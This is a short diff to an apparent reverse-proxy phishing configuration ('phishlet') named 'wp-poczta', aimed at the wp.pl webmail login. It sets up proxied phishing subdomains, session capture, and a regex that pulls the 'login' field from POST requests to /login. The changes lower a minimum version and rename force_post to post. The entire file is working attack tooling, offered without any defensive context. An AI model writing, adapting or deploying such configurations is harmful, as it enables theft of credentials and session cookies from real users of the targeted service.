@@ -1,6 +1,6 @@
 name: 'wp-poczta'
 author: '@user'
-min_ver: '3.0.0'
+min_ver: '2.3.0'
 
 proxy_hosts:
   - {phish_sub: '', orig_sub: '', domain: 'wp.pl', session: true, is_landing: true}
@@ -31,7 +31,7 @@ login:
   domain: 'profil.wp.pl'
   path: '/login'
 
-force_post:
+post:
   - path: '/login'
     search:
       - {key: 'login', search: '([^\s]+)'}
